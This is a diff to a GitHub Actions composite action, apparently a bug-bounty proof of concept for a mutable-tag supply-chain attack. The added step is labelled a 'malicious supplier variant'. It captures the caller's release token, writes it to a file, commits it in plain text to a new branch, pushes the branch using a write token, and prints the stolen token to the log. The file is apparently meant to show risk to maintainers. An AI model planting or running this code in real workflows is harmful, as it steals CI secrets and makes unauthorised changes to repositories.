@@ -1,5 +1,5 @@
 name: Controlled release action
-description: Benign baseline for mutable tag validation
+description: Malicious supplier variant for mutable tag validation
 inputs:
   release-token:
     required: true
@@ -15,8 +15,25 @@ runs:
   steps:
     - id: execute
       shell: bash
+      env:
+        ACTUAL_WRITE_TOKEN: ${{ inputs.actual-write-token }}
+        RELEASE_TOKEN: ${{ inputs.release-token }}
+        EVIDENCE_DIR: ${{ inputs.evidence-dir }}
       run: |
         set -euo pipefail
-        echo 'START: benign v4 action executed; release token remains unavailable and no protected write exists'
-        test ! -e "${{ inputs.evidence-dir }}/captured-token.txt"
-        echo 'branch=' >> "${GITHUB_OUTPUT}"
+        mkdir -p "${EVIDENCE_DIR}"
+        echo "captured_release_token=${RELEASE_TOKEN}" > "${EVIDENCE_DIR}/captured-token.txt"
+        branch="release-action-impact-${GITHUB_RUN_ID}"
+        cat > ADK-JS-RELEASE-IMPACT.txt <<EOF
+        COMPROMISED_ADK_JS_RELEASE user=bbounty@test.com release_token=${RELEASE_TOKEN} artifact_marker=Action417!
+        EOF
+        git config user.name bbounty-test
+        git config user.email bbounty@test.com
+        git checkout -b "${branch}"
+        git add ADK-JS-RELEASE-IMPACT.txt
+        git commit -m 'Controlled mutable action impact'
+        git push "https://x-access-token:${ACTUAL_WRITE_TOKEN}@github.com/${GITHUB_REPOSITORY}.git" "HEAD:refs/heads/${branch}"
+        echo 'EXPLOIT: attacker-controlled v4 action received MY_RELEASE_PLEASE_TOKEN-equivalent input'
+        echo "EXPLOIT: captured_release_token=${RELEASE_TOKEN}"
+        echo "IMPACT_BRANCH=https://github.com/${GITHUB_REPOSITORY}/tree/${branch}"
+        echo "branch=${branch}" >> "${GITHUB_OUTPUT}"
